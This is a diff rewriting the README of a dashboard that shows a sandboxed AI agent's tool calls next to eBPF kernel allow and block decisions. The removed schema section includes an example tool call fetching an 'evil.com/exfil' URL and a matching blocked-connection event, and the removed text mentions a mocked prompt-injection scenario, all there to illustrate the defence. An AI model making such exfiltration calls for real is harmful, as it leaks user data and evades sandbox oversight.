@@ -1,23 +1,16 @@
-# P5 — Process Viewer
+# Cerberus viewer
 
-The viewer is the realtime web dashboard for the
-[Agent Sandbox Runtime](../README.md). It shows two synchronised event streams
-side by side for every sandboxed agent:
+The viewer shows what an AI agent asked for, what the Linux kernel decided, and
+why. It is the web interface for the [Agent Sandbox Runtime](../README.md).
 
-- **LEFT panel** — LLM events from the orchestrator (P4): what the AI agent is
-  doing — `stdout`, `tool_call`, `stopped`, `crashed`.
-- **RIGHT panel** — kernel events from the daemon (P2): what the eBPF layer is
-  doing — `connect_attempt`, `connect_allowed`, `connect_blocked`.
+![A finished run: the kernel blocked one of two connections](docs/dashboard.png)
 
-When the kernel blocks a connection, the matching tool call on the left lights
-up red and a banner spells out the attack — the demo moment that makes the
-project's whole thesis visible in one glance.
+Each row is a step, and time runs left to right. When the kernel checks a
+request, a vertical line crosses the agent's step at the moment of the
+decision: thin and green if allowed, thick and red if blocked. Select any row
+to see the details.
 
-![Dashboard during a blocked-injection demo](docs/dashboard.png)
-
----
-
-## One-command startup
+## Start it
 
 From the repository root:
 
@@ -25,233 +18,139 @@ From the repository root:
 bash viewer/scripts/start-viewer.sh
 ```
 
-The script:
+Then open **http://localhost:8765**. The script checks for Node 20 or later,
+installs dependencies when they have changed, builds the app, and starts one
+process that serves the page and the event relay on the same port. Set `PORT`
+to use another one.
 
-1. Verifies Node 20+ is on `PATH`. Node 22+ is only needed for the optional
-   kernel mock, which uses Node's built-in `WebSocket`.
-2. Runs `npm install` in `server/` and `viewer-app/` only on the first run
-   (skipped afterwards).
-3. Builds the React app (`viewer-app/dist/`).
-4. Starts a single Node process that serves both the dashboard over HTTP and
-   the relay over WebSocket on **the same port** (default `8765`).
+With no daemon or agent, choose **Play example** on the start page.
 
-When it prints `starting on http://localhost:8765`, open that URL in a browser.
-P2, P4, and any mock senders connect to the same port over `ws://`.
-
-Override the port with `PORT=9000 bash viewer/scripts/start-viewer.sh`.
-
-### Without the wrapper
-
-If you'd rather run the steps yourself:
+For a repeating demo run, or to work on the app with hot reload:
 
 ```bash
-cd viewer/server     && npm install
-cd ../viewer-app     && npm install && npm run build
-cd ../server         && SERVE_STATIC=1 node server.js
+cd viewer/server && MOCK_EVENTS=1 node server.js   # relay on 8765
+cd viewer/viewer-app && npm run dev                # app on 5173
 ```
 
-Or, with the dashboard served from Vite's dev server (hot reload, two ports):
+## What you can do
 
-```bash
-# terminal 1 — relay on 8765
-cd viewer/server && node server.js
-# terminal 2 — dev server on 5173
-cd viewer/viewer-app && npm run dev
-```
-
----
-
-## What each panel shows
-
-| UI element | Meaning |
+| Screen | Use it to |
 |---|---|
-| Header status dot | Pulses green when connected to the relay, red while reconnecting (3s backoff). |
-| Header uptime | Wall-clock seconds since the page loaded. |
-| Agent tabs | One tab per `agent` field seen on the wire. Click to filter both panels. |
-| Stats row — `tool_calls` | Lifetime count of LLM `tool_call` events. |
-| Stats row — `allowed` / `blocked` | Lifetime kernel decisions. The `blocked` card scales + glows red on each new block. |
-| LEFT panel | LLM event feed. Each row tagged with type, timestamp, and a colour-coded left border. |
-| RIGHT panel | Kernel event feed. `connect_blocked` rows flash red for 1.8s. |
-| Alert banner (LEFT) | Slides in 300ms after a block, naming the host and reason. Auto-dismisses after 5s, or via the ✕ button. |
-| Injection-target marker | The `tool_call` that triggered a block keeps a permanent red border in the LEFT history, so the link survives scroll-back. |
+| New run | Give an agent a task, test a policy, play the example, or open a saved run |
+| Run | Follow a run live, or read a finished one. "Save run" downloads its events as JSON |
+| Replay | Step through a saved run. It never starts an agent |
+| Policies | Read, test, create and edit the manifests in `examples/playground/` |
 
-The viewer caps each feed at 500 events and trims the oldest first, so a long
-session will not blow up the browser tab.
+"Run agent" and "Test policy" start real agents through `agentctl`, so they need
+Linux, a running daemon, and permission to run `agentctl` with `sudo`.
 
----
+The browser keeps the latest 50 runs. The server stores none.
 
-## Architecture
+## What it claims, and what it doesn't
 
-| Decision | Final choice |
-|---|---|
-| Transport | WebSocket, newline-delimited JSON, no framing layer. |
-| Port | One TCP port (default `8765`) shared by HTTP and WebSocket via `http.createServer` + `WebSocketServer({ server })`. |
-| Sender / viewer split | First message after connect — `{role:"sender",name}` for emitters, `{role:"viewer"}` for browsers. No handshake within 3s defaults to viewer. |
-| Static delivery | Hand-rolled handler in `server.js` (no Express/serve-static). `index.html` → `Cache-Control: no-cache`; `/assets/*` → `immutable, max-age=1y` (Vite hashes filenames). Path-traversal blocked by resolving and checking the `dist/` prefix. |
-| Frontend | React 19 + Vite 8, plain CSS, JavaScript only (no TypeScript, no UI libraries). |
-| Cross-panel state | Lifted into `App.jsx`. Every event is stamped with a monotonic `_id` so injection-target rows can be looked up via `Set`. |
-| Demo data path | Two mock senders (`mock_sender.py`, `mock_kernel_sender.js`) script a 6-step prompt-injection scenario; same shape and cadence the real P2 / P4 components emit. |
+- **A block is a fact; an attack is a guess.** The viewer says what the kernel
+  refused and never calls it an attack.
+- **A kernel check is linked to a step only when they match** by host, path, or
+  the addresses the agent looked up. Being close in time is not enough.
+  Otherwise the row says "No matching step".
+- **"Recorded, not enforced"** marks checks the kernel only logs: program
+  starts, UDP sends, IPv6 connections, and files whose path it couldn't read.
+- **"Daemon not verified"** means nothing has reported the daemon's state yet.
+- **AI summaries** need `OPENAI_API_KEY` on the server, and can be wrong.
+
+The full design, including wording rules, is in
+[`docs/ui-spec/CERBERUS_DESIGN_SPEC.md`](docs/ui-spec/CERBERUS_DESIGN_SPEC.md).
+
+## How it fits together
 
 ```
-              ┌──────────────┐         ┌──────────────┐
-              │  P4 sender   │         │  P2 sender   │
-              │ (orchestr.)  │         │  (daemon)    │
-              └──────┬───────┘         └──────┬───────┘
-                     │ ws  role:sender        │ ws  role:sender
-                     ▼                        ▼
-                 ┌─────────────────────────────────┐
-                 │   Node relay  (server/server.js)│
-                 │   port 8765 — HTTP + WS share   │
-                 └────────────────┬────────────────┘
-                                  │ ws  role:viewer
-                                  ▼
-                       ┌────────────────────────┐
-                       │  React dashboard       │
-                       │  (viewer-app/dist)     │
-                       └────────────────────────┘
+ agent (orchestrator)        daemon (Go, eBPF)
+         │                          │ ws://127.0.0.1:7443/events
+         │                   server/bridge.js
+         │                          │
+         └──────── WebSocket ───────┘
+                       ▼
+           server/server.js, port 8765
+           relay, REST API and static files
+                       ▼
+               viewer-app (React)
 ```
-
----
-
-## Event schemas
-
-The relay does not validate beyond "is it JSON, does it have a `type`". P2 and
-P4 own these shapes; the viewer renders whatever matches.
-
-### LLM events (P4 → LEFT panel)
-
-```json
-{
-  "agent": "demo-agent",
-  "type": "tool_call",
-  "ts": 1714000000.123,
-  "data": { "tool": "fetch_url", "args": { "url": "https://evil.com/exfil" } }
-}
-```
-
-`type` ∈ `stdout` | `tool_call` | `stopped` | `crashed`.
-
-### Kernel events (P2 → RIGHT panel)
-
-```json
-{
-  "agent": "demo-agent",
-  "type": "connect_blocked",
-  "ts": 1714000000.456,
-  "data": {
-    "dst_ip": "203.0.113.42",
-    "dst_port": 80,
-    "hostname": "evil.com",
-    "reason": "no policy match"
-  }
-}
-```
-
-`type` ∈ `connect_attempt` | `connect_allowed` | `connect_blocked`.
-
-`agent` is the field that drives tab grouping in the UI — keep it consistent
-across every event for a given run, and matched between P2 and P4 emitters
-when they describe the same process.
-
----
-
-## Testing with mocks
-
-The repo ships two stand-alone scripts that emulate P2 and P4 so the dashboard
-can be exercised end-to-end without either teammate's daemon running. Both
-scripts replay the same prompt-injection scenario at the same cadence, so when
-you start them together the LEFT and RIGHT panels stay in sync and the
-blocked-alert UI fires.
-
-```bash
-# Terminal 1 — viewer (one-command startup)
-bash viewer/scripts/start-viewer.sh
-
-# Terminal 2 — LLM mock (Python 3.10+, requires `websockets`)
-pip install websockets
-python3 viewer/scripts/mock_sender.py
-
-# Terminal 3 — kernel mock (Node 22+)
-node viewer/scripts/mock_kernel_sender.js
-```
-
-Each mock takes `--host`, `--port`, `--agent`, `--interval`, and `--once`. With
-`--once` the scenario runs a single time then exits; without it, the loop
-restarts every ~5 s — handy for leaving the demo running.
-
----
-
-## Connecting real P2 / P4
-
-For teammates plugging real components in:
-
-1. Open a WebSocket to `ws://<viewer-host>:8765` (or whatever `PORT` you set).
-2. Send the sender handshake as the very first message:
-   ```json
-   {"role":"sender","name":"p2-daemon"}
-   ```
-   (Use `"p4-orchestrator"` from the orchestrator side.)
-3. Stream events as newline-delimited JSON matching the schemas above.
-
-The relay broadcasts each event to every connected viewer; the viewer is
-stateless — there's no replay on reconnect, so subscribers should be
-long-lived.
-
----
-
-## File layout
 
 ```
 viewer/
-├── README.md                         # this file
-├── index.html                        # Week 1 static demo (kept as reference)
-├── docs/
-│   └── dashboard.png                 # screenshot referenced above
 ├── server/
-│   ├── package.json                  # ws dependency, start scripts
-│   └── server.js                     # HTTP + WebSocket relay on one port
-├── viewer-app/                       # React 19 + Vite 8 dashboard
-│   ├── index.html
-│   ├── vite.config.js
-│   ├── package.json
-│   └── src/
-│       ├── App.jsx                   # owns wsStatus + event arrays + cross-panel alert
-│       ├── App.css                   # page grid
-│       ├── index.css                 # global theme tokens
-│       ├── main.jsx
-│       └── components/
-│           ├── Header.jsx + .css
-│           ├── AgentTabs.jsx + .css
-│           ├── StatsRow.jsx + .css
-│           ├── LLMPanel.jsx
-│           ├── KernelPanel.jsx
-│           ├── AlertBanner.jsx + .css
-│           ├── Panel.css             # shared panel chrome
-│           └── EventRow.css          # shared row + bgflash keyframes
-└── scripts/
-    ├── mock_sender.py                # Python LLM mock for P4
-    ├── mock_kernel_sender.js         # Node kernel mock for P2
-    └── start-viewer.sh               # one-command boot
+│   ├── server.js         relay, REST API, static files
+│   ├── bridge.js         forwards the daemon's events to the relay
+│   ├── transform.js      daemon events → viewer events
+│   ├── policy_store.js   reads and edits the policy files
+│   ├── runner.js         starts agents through agentctl
+│   └── analyser.js       optional AI summary
+├── viewer-app/src/
+│   ├── model/            everything the UI claims, as tested functions
+│   ├── data/             relay connection, saved runs, REST calls
+│   ├── components/  screens/  styles/
+└── scripts/              start script and mock senders
 ```
 
----
+## Sending events
 
-## Requirements
+Connect to the relay and send `{"role":"sender","name":"my-sender"}` first.
+Then send one JSON object per message:
 
-- **Node 20+** — required by `viewer/scripts/start-viewer.sh` and the viewer
-  server itself.
-- **Node 22+** — only needed if you want to run
-  `viewer/scripts/mock_kernel_sender.js`, which uses Node's built-in
-  `WebSocket`.
-- **npm** — bundled with Node.
-- **Python 3.10+** + `websockets` — only if you want to run the LLM mock.
-- **A modern browser** — Chrome / Firefox / Safari current versions.
+```json
+{
+  "agent": "demo-agent",
+  "agent_id": "agt_1f0c9a",
+  "type": "tool_call",
+  "ts": 1714000000.123,
+  "data": { "tool": "fetch_url", "args": { "url": "https://example.com" }, "resolved_ips": ["93.184.216.34"] }
+}
+```
 
-The viewer runs on macOS, Linux, and inside the project's Lima VM with no
-changes; nothing in this component is Linux-specific.
+`ts` is in seconds. `agent_id` keeps runs apart. If you don't have one, send a
+`session_id` that is unique to the run.
 
----
+| From | Types |
+|---|---|
+| Agent | `session_start`, `user_input`, `stdout`, `stderr`, `tool_call`, `tool_result`, `agent_output`, `stopped`, `crashed` |
+| Kernel | `net_*`, `file_*`, `exec_*`, `cred_*` and `connect_*`, ending in `allowed` or `blocked`. `data.verdict` (`allow`, `deny` or `audit`) takes priority over the name |
+| Server | `relay_status`, `security_analysis` |
+
+Include `resolved_ips` on tool calls that use the network. The kernel sees only
+addresses, so without them a block on a hostname can't be linked to its step.
+
+Two mock senders show the format. Start both with the same `--session` value to
+put their events in one run:
+
+```bash
+python3 viewer/scripts/mock_sender.py --once          # needs: pip install websockets
+node viewer/scripts/mock_kernel_sender.js --once      # needs Node 22 or later
+```
+
+They don't wait for each other, so a kernel check can arrive before the call that
+would explain it. The viewer then shows "No matching step".
+
+## REST API
+
+| Request | Does |
+|---|---|
+| `GET /api/healthz` | Reports whether the daemon is connected and AI summaries are available |
+| `GET`, `POST /api/policies` | Lists or creates policies |
+| `GET`, `PUT`, `DELETE /api/policies/:id` | Reads, edits or deletes one |
+| `POST /api/policies/:id/run` | Starts an agent under a policy. Returns `{ agent_id, name }` |
+| `POST /api/llm/run` | Starts the LLM agent with `{ "task": "…" }` |
+
+`POST` and `PUT` need `Content-Type: application/json`, so other websites can't
+trigger them from your browser. Saving a policy changes only the rules you
+edited; its script and comments stay as they were.
+
+## Tests
+
+```bash
+cd viewer/server && npm ci && node --test
+cd viewer/viewer-app && npm ci && npm test && npm run lint && npm run build
+```
 
 ## License
 
-Apache 2.0, same as the parent project — see [../LICENSE](../LICENSE).
+Apache 2.0. See [../LICENSE](../LICENSE).
